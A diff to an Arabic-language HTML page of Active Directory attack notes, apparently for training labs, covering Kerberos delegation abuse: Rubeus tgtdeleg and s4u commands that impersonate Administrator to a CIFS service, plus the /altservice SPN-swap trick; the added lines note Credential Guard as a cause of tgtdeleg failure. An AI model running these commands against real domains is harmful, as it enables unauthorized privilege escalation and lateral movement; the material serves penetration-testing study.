@@ -326,6 +326,9 @@ smbclient.py -k -no-pass north.sevenkingdoms.local/Administrator@winterfell</cod
 <p class="k k-note"><strong>الفكرة‏:‏</strong> لو إنت شغّال <strong>كـ</strong> حساب الخدمة (مثلًا shell من الـ web app اللي شغال بيه) ومعاكش باسورده‏،‏ <strong><code>tgtdeleg</code></strong> بيستغل GSS-API ويطلّعلك <strong>TGT صالح (بالـ session key)</strong> لليوزر الحالي <strong>من غير elevation</strong> — وبعدين <code>s4u</code> بيه‏.‏</p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Rubeus.exe tgtdeleg /nowrap
 Rubeus.exe s4u /ticket:&lt;TGT from tgtdeleg&gt; /impersonateuser:Administrator /msdsspn:&quot;CIFS/dcorp-mssql.dollarcorp.moneycorp.LOCAL&quot; /ptt</code></pre></div>
+<blockquote>
+<p class="k k-ref"><strong><code>tgtdeleg</code> فشل؟</strong> غالبًا بسبب Credential Guard‏.‏ السبب والبدائل في <a href="AD-Credential-Dumping.html">AD-Credential-Dumping</a> قسم 3‏.‏</p>
+</blockquote>
 <h3 id="AD-Kerberos-Delegation-s17">2.4 الحيلة الكبيرة‏:‏ <code>/altservice</code> (الـ SPN مش متشفّر) <a class="anchor" href="#AD-Kerberos-Delegation-s17" aria-label="لينك القسم ده">#</a></h3>
 <p class="k k-note"><strong>الفكرة‏:‏</strong> اسم الخدمة (<code>sname</code>) جوه الـ TGS <strong>برّه الجزء المتشفّر</strong> ‏←‏ تقدر تطلب تذكرة لخدمة مسموحة (زي <code>TIME</code>) وتغيّر اسمها لأي خدمة تانية <strong>على نفس الجهاز</strong> (كلهم متشفرين بنفس مفتاح حساب الجهاز)‏.‏</p>
 <div class="table" tabindex="0"><table><thead><tr>
